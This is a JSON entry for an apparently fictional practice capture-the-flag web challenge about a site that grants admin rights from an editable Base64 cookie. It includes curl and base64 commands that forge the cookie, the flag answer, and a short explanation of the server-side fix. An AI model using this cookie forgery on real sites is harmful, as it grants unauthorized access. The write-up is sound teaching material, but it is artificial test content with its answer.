@@ -1,0 +1,41 @@
+{
+  "slug": "taisp-practice-26-level-1-cookie-jar",
+  "competition": "TAISP Practice CTF 2026",
+  "year": 2026,
+  "level": 1,
+  "title": "Cookie Jar",
+  "category": "Web",
+  "topics": [
+    "Cookies",
+    "Client-side trust"
+  ],
+  "solvers": [
+    "Sample Team"
+  ],
+  "summary": "The site decided who was an admin from a cookie the browser could edit.",
+  "challenge": "A login page lets anyone sign in as a guest. The admin dashboard holds the flag. (Made-up challenge for the demo.)",
+  "files": [],
+  "steps": [
+    {
+      "title": "Log in as a guest and inspect cookies",
+      "text": "After logging in, the browser's DevTools (Application → Cookies) show a cookie `role=Z3Vlc3Q=`. That's Base64 for `guest`.",
+      "code": "$ echo Z3Vlc3Q= | base64 -d\nguest",
+      "lang": "bash"
+    },
+    {
+      "title": "Change the role to admin",
+      "text": "Encode `admin`, put it in the cookie, and reload `/dashboard`.",
+      "code": "$ echo -n admin | base64\nYWRtaW4=\n$ curl -s -b \"role=YWRtaW4=\" https://practice.example/dashboard | grep -o \"TAISP{[^}]*}\"",
+      "lang": "bash"
+    }
+  ],
+  "why": "The server trusted a value stored on the user's side. Roles should be checked on the server (or signed so they can't be edited).",
+  "tools": [
+    "Browser DevTools",
+    "curl",
+    "base64"
+  ],
+  "flag": "TAISP{n3v3r_trust_th3_c00k13}",
+  "added": "2026-12-12",
+  "sample": true
+}
